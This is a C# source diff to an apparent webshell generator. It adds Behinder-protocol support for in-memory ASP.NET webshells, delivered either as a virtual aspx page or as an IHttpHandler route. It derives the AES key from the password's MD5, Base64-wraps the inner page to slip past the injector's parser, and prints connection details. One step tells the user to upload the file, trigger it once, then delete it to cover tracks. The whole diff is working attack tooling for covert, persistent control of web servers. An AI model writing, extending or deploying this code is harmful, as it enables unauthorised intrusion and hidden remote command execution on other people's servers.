@@ -48,6 +48,11 @@ public static class GenerateCommand
             return 1;
         }
         if (!validProtocols.Contains(opts.ShellProtocol)) { Console.Error.WriteLine($"Error: --shell '{opts.ShellProtocol}' not supported. Valid: {string.Join(", ", validProtocols)}"); return 1; }
+        if (opts.ShellProtocol == "behinder" && opts.ShellType != "vpp" && opts.ShellType != "route")
+        {
+            Console.Error.WriteLine("Error: behinder protocol supports --type vpp (virtual page) or route; other types are not implemented for behinder.");
+            return 1;
+        }
 
         string key = opts.Key ?? DeriveKey(opts.Password, opts.ShellProtocol);
         var rng = new Randomizer.SeedRandom(opts.Seed);
@@ -55,6 +60,13 @@ public static class GenerateCommand
         string cls = rng.NextClassName();
         string virtualPath = opts.VirtualPath ?? rng.NextVirtualPath();
         string triggerName = opts.HeaderName ?? rng.NextHexString(8);
+
+        // Behinder aspx protocol key is UTF8(md5(password)[0:16]); it is independent of
+        // the --key option, which only applies to the Godzilla protocol.
+        if (opts.ShellProtocol == "behinder")
+        {
+            key = BehinderKey(opts.Password);
+        }
 
         Console.WriteLine($"[+] namespace: {ns}");
         Console.WriteLine($"[+] class:     {cls}");
@@ -101,13 +113,31 @@ public static class GenerateCommand
         if (opts.OutputFile != null)
             Console.WriteLine($"[+] payload: {Path.GetFullPath(opts.OutputFile)}  (type={opts.ShellType}, shell={opts.ShellProtocol}, target={opts.TargetFramework})");
         Console.WriteLine("[+] upload and access once to trigger injection, then delete the file");
-        PrintConnectionInfo(opts, key);
+        PrintConnectionInfo(opts, key, virtualPath);
         return 0;
     }
 
-    static void PrintConnectionInfo(GenerateOptions opts, string key)
+    static void PrintConnectionInfo(GenerateOptions opts, string key, string virtualPath)
     {
         Console.WriteLine($"[+] {opts.ShellProtocol} connection:");
+        if (opts.ShellProtocol == "behinder")
+        {
+            string basePath = "/" + virtualPath.Replace("\\", "/").Trim('/');
+            Console.WriteLine($"    URL:    http://<target>{basePath}/{(opts.ShellType == "route" ? "x.aspx" : "shell.aspx")}");
+            Console.WriteLine($"    Pass:   {opts.Password}");
+            Console.WriteLine($"    Key:    UTF8(md5(pass)[0:16]) = {key}");
+            if (opts.ShellType == "route")
+            {
+                Console.WriteLine($"    Prot:   Behinder 4.x; --type route (IHttpHandler, no compile cache)");
+                Console.WriteLine($"    Enc:    legacy AES-CBC (GUI default) + Base64/AES-ECB (id=28)");
+            }
+            else
+            {
+                Console.WriteLine($"    Prot:   Behinder 4.x; --type vpp (virtual page)");
+                Console.WriteLine($"    Enc:    legacy AES-CBC (GUI default) + Base64/AES-ECB (id=28)");
+            }
+            return;
+        }
         Console.WriteLine($"    URL:    http://<target>/any-existing-page");
         Console.WriteLine($"    Pass:   {opts.Password}");
         if (opts.ShellProtocol == "godzilla")
@@ -115,11 +145,6 @@ public static class GenerateCommand
             Console.WriteLine($"    Key:    {key}");
             Console.WriteLine($"    Enc:    AES-128");
             Console.WriteLine($"    Type:   C#");
-        }
-        else if (opts.ShellProtocol == "behinder")
-        {
-            Console.WriteLine($"    Key:    MD5({opts.Password})[0:16]");
-            Console.WriteLine($"    Prot:   Behinder 4.x");
         }
         else if (opts.ShellProtocol == "antsword")
         {
@@ -142,11 +167,26 @@ public static class GenerateCommand
         return BitConverter.ToString(hash).Replace("-", "").ToLowerInvariant()[..16];
     }
 
+    static string BehinderKey(string password)
+    {
+        // Behinder aspx protocol uses UTF8(md5(password)[0:16]) as the AES-128 key.
+        return DeriveKey(password, "behinder");
+    }
+
     static string RenderTemplate(GenerateOptions opts, string ns, string cls, string key, string virtualPath, string triggerName)
     {
-        string quotedPass = "\"" + opts.Password.Replace("\"", "\\\"") + "\"";
+        string quotedPass = "\"" + opts.Password.Replace("\\", "\\\\").Replace("\"", "\\\"") + "\"";
         string quotedTrigger = "\"" + triggerName.Replace("\"", "\\\"") + "\"";
         string quotedKey = "\"" + key.Replace("\"", "\\\"") + "\"";
+
+        // Behinder shells need a host that exposes Encrypt/Decrypt (the payload reflects
+        // them). Two shapes: vpp serves a virtual aspx page (ASP.NET compiles it, leaving
+        // cache files) and route serves an IHttpHandler (nothing to compile).
+        if (opts.ShellProtocol == "behinder")
+        {
+            return RenderBehinder(opts, ns, cls, key, virtualPath);
+        }
+
         string members, trigger, randomStr;
 
         if (opts.ShellProtocol == "godzilla")
@@ -158,12 +198,6 @@ public static class GenerateCommand
                 .Replace("{{XOR_KEY}}", "0x" + xorKey.ToString("X2"));
             trigger = Shells.GodzillaCSharp.TriggerBlock.Replace("{{PASSWORD}}", quotedTrigger).Replace("{{KEY}}", quotedKey);
             randomStr = Shells.GodzillaCSharp.RandomStringBlock;
-        }
-        else if (opts.ShellProtocol == "behinder")
-        {
-            members = Shells.BehinderNet.MembersBlock.Replace("{{PASSWORD}}", quotedPass);
-            trigger = Shells.BehinderNet.TriggerBlock.Replace("{{PASSWORD}}", quotedPass);
-            randomStr = Shells.BehinderNet.RandomStringBlock;
         }
         else
         {
@@ -188,5 +222,35 @@ public static class GenerateCommand
             .Replace("{{TRIGGER_BLOCK}}", trigger)
             .Replace("{{RANDOM_STRING}}", randomStr)
             .Replace("{{LISTENER_URL}}", opts.Header ?? "http://*:80/godzilla/");
+    }
+
+    static string RenderBehinder(GenerateOptions opts, string ns, string cls, string key, string virtualPath)
+    {
+        string quotedPass = "\"" + opts.Password.Replace("\\", "\\\\").Replace("\"", "\\\"") + "\"";
+        string quotedKey = "\"" + key.Replace("\"", "\\\"") + "\"";
+        string appRelative = "/" + virtualPath.Replace("\\", "/").Trim('/');
+
+        if (opts.ShellType == "route")
+        {
+            return Templates.BehinderRouteTemplate.Source
+                .Replace("{{NAMESPACE}}", ns)
+                .Replace("{{CLASSNAME}}", cls)
+                .Replace("{{PASSWORD}}", quotedPass)
+                .Replace("{{KEY}}", quotedKey)
+                .Replace("{{MARKER}}", "\"" + appRelative.ToLowerInvariant().Replace("\"", "\\\"") + "\"");
+        }
+
+        // The page source is embedded as Base64 so the outer aspx parser of the injector
+        // never sees <%@ directives or <% blocks from the inner page.
+        string page = Templates.BehinderPageTemplate.PageSource.Replace("{{KEY}}", quotedKey);
+        string pageB64 = "\"" + Convert.ToBase64String(System.Text.Encoding.UTF8.GetBytes(page)) + "\"";
+
+        return Templates.BehinderPageTemplate.RegistrarSource
+            .Replace("{{NAMESPACE}}", ns)
+            .Replace("{{CLASSNAME}}", cls)
+            .Replace("{{PASSWORD}}", quotedPass)
+            .Replace("{{KEY}}", quotedKey)
+            .Replace("{{VIRTUAL_PATH}}", "\"" + appRelative.Replace("\"", "\\\"") + "\"")
+            .Replace("{{PAGE_B64}}", pageB64);
     }
 }
